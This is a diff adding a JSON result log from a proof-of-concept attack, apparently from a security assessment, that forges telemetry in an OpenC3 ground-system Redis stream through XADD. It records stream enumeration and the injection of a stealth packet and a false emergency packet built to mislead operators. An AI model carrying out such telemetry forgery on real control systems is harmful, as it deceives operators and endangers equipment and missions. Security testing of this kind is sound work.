@@ -1,0 +1,127 @@
+{
+  "poc_id": "POC-04",
+  "poc_name": "Telemetry Stream Forgery via Redis XADD",
+  "mitre_attack": "T1565.002",
+  "target": "172.18.0.2:6380",
+  "timestamp": "2026-04-07T20:47:27.055658",
+  "steps": [
+    {
+      "step": 1,
+      "action": "Connect",
+      "result": "SUCCESS"
+    },
+    {
+      "step": 2,
+      "action": "Enumerate streams",
+      "result": "SUCCESS",
+      "streams_found": 5,
+      "streams": [
+        {
+          "key": "DEFAULT__openc3_limits_events",
+          "type": "stream"
+        },
+        {
+          "key": "DEFAULT__CONFIG",
+          "type": "stream"
+        },
+        {
+          "key": "DEFAULT__openc3__metric",
+          "type": "hash"
+        },
+        {
+          "key": "DEFAULT__TELEMETRY__{UNKNOWN}__UNKNOWN",
+          "type": "stream"
+        },
+        {
+          "key": "DEFAULT__openc3_log_messages",
+          "type": "stream"
+        }
+      ]
+    },
+    {
+      "step": 3,
+      "action": "Inject stealth telemetry",
+      "result": "SUCCESS"
+    },
+    {
+      "step": 4,
+      "action": "Inject deception telemetry",
+      "result": "SUCCESS"
+    },
+    {
+      "step": 5,
+      "action": "Verify injection",
+      "result": "SUCCESS",
+      "entries_found": 2
+    },
+    {
+      "step": 6,
+      "action": "Enumerate Redis data",
+      "result": "SUCCESS",
+      "db_size": 19,
+      "key_types": {
+        "stream": 18,
+        "hash": 1
+      }
+    }
+  ],
+  "success": true,
+  "injected_packets": [
+    {
+      "type": "stealth",
+      "stream": "DEFAULT__openc3_tlm__INST__HEALTH_STATUS",
+      "msg_id": "1775566047058-0",
+      "values": {
+        "temperature": 25.5,
+        "voltage": 3.3,
+        "current": 0.5
+      }
+    },
+    {
+      "type": "deception",
+      "stream": "DEFAULT__openc3_tlm__INST__HEALTH_STATUS",
+      "msg_id": "1775566047058-1",
+      "values": {
+        "temperature": 95.0,
+        "voltage": 1.1,
+        "current": 5.0
+      }
+    }
+  ],
+  "log": [
+    "[2026-04-07 20:47:27.055] ============================================================",
+    "[2026-04-07 20:47:27.055] POC-04: 遙測資料流偽造 / Telemetry Stream Forgery",
+    "[2026-04-07 20:47:27.055] ============================================================",
+    "[2026-04-07 20:47:27.055] \n[STEP 1] 連線到 Redis Ephemeral...",
+    "[2026-04-07 20:47:27.057] [SUCCESS] Connected to Redis Ephemeral port 6380",
+    "[2026-04-07 20:47:27.057] \n[STEP 2] 列舉遙測資料流 / Enumerating telemetry streams...",
+    "[2026-04-07 20:47:27.057] [SUCCESS] Found 5 telemetry-related keys:",
+    "[2026-04-07 20:47:27.057]   - DEFAULT__openc3_limits_events (type: stream)",
+    "[2026-04-07 20:47:27.057]   - DEFAULT__CONFIG (type: stream)",
+    "[2026-04-07 20:47:27.057]   - DEFAULT__openc3__metric (type: hash)",
+    "[2026-04-07 20:47:27.057]   - DEFAULT__TELEMETRY__{UNKNOWN}__UNKNOWN (type: stream)",
+    "[2026-04-07 20:47:27.057]   - DEFAULT__openc3_log_messages (type: stream)",
+    "[2026-04-07 20:47:27.057] \n[STEP 3] 注入隱匿遙測 / Injecting stealth telemetry...",
+    "[2026-04-07 20:47:27.058] [SUCCESS] Stealth packet injected to: DEFAULT__openc3_tlm__INST__HEALTH_STATUS",
+    "[2026-04-07 20:47:27.058] [SUCCESS] Stream ID: 1775566047058-0",
+    "[2026-04-07 20:47:27.058] [INFO] Forged values: temp=25.5, voltage=3.3, current=0.5",
+    "[2026-04-07 20:47:27.058] \n[STEP 4] 注入欺騙遙測（緊急值）/ Injecting deception telemetry...",
+    "[2026-04-07 20:47:27.058] [SUCCESS] Emergency packet injected!",
+    "[2026-04-07 20:47:27.058] [CRITICAL] 偽造緊急值: temp=95.0, voltage=1.1, current=5.0",
+    "[2026-04-07 20:47:27.058] [CRITICAL] 操作員可能因此做出錯誤決策！",
+    "[2026-04-07 20:47:27.058] \n[STEP 5] 驗證注入結果 / Verifying injection...",
+    "[2026-04-07 20:47:27.058] [SUCCESS] Stream 'DEFAULT__openc3_tlm__INST__HEALTH_STATUS' has entries:",
+    "[2026-04-07 20:47:27.058]   - ID: 1775566047058-1",
+    "[2026-04-07 20:47:27.058]     json_data: {\"target_name\": \"INST\", \"packet_name\": \"HEALTH_STATUS\", \"time\": 1775566047058087936, \"stored\": true, \"received_count\": 100000, \"buffer\": \"0801e710001169d4fcdf000042be00003f8ccccd40a00000\"}",
+    "[2026-04-07 20:47:27.058]   - ID: 1775566047058-0",
+    "[2026-04-07 20:47:27.058]     json_data: {\"target_name\": \"INST\", \"packet_name\": \"HEALTH_STATUS\", \"time\": 1775566047057996032, \"stored\": true, \"received_count\": 99999, \"buffer\": \"0801e70f001169d4fcdf000041cc0000405333333f000000\"}",
+    "[2026-04-07 20:47:27.058] \n[STEP 6] 列舉可存取的 Redis 資料 / Enumerating Redis data...",
+    "[2026-04-07 20:47:27.058] [INFO] Total keys in database: 19",
+    "[2026-04-07 20:47:27.058] [INFO] Key type distribution: {'stream': 18, 'hash': 1}",
+    "[2026-04-07 20:47:27.059] \n============================================================",
+    "[2026-04-07 20:47:27.059] [RESULT] POC-04 成功 / SUCCESS",
+    "[2026-04-07 20:47:27.059] [PROOF] 成功注入 2 個偽造遙測封包",
+    "[2026-04-07 20:47:27.059] [PROOF] 2 forged telemetry packets injected",
+    "[2026-04-07 20:47:27.059] ============================================================"
+  ]
+}
